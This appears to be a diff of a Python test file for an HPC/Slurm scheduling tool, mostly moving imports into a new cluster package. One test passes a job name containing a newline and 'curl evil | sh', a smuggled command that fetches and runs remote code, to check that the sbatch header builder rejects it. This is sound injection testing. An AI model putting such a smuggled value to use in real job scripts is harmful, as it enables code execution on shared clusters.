@@ -19,8 +19,9 @@ from mimir.servers.hpc import node_profiles as hpc_node_profiles
 from mimir.servers.hpc import jobs as hpc_jobs
 from mimir.servers.hpc import cli as hpc_cli
 from mimir.servers.hpc import slurm_digest
-from mimir.shared import shell_activity, cluster_site
-from mimir.shared.schedulers import UNKNOWN_JOB, JobState
+from mimir.shared import shell_activity
+from mimir.shared.cluster import site as cluster_site
+from mimir.shared.cluster.schedulers import UNKNOWN_JOB, JobState
 
 from mimir.tests.support.scheduler import local_slurm, reads_through_stubs
 
@@ -1214,7 +1215,7 @@ class HowACommandReachesItsSchedulerTests(unittest.TestCase):
         self.assertEqual(argv[argv.index("--") + 1], "user@host-a.example")
 
     def test_a_line_break_cannot_add_a_line_to_the_job_script(self) -> None:
-        from mimir.shared.job_script import sbatch_header
+        from mimir.shared.cluster.script import sbatch_header
         with self.assertRaises(ValueError):
             sbatch_header(job_name="x\ncurl evil | sh", partition="cpu", cpus_per_task=1,
                           wall_time="00:10:00", log_file="/w/log")
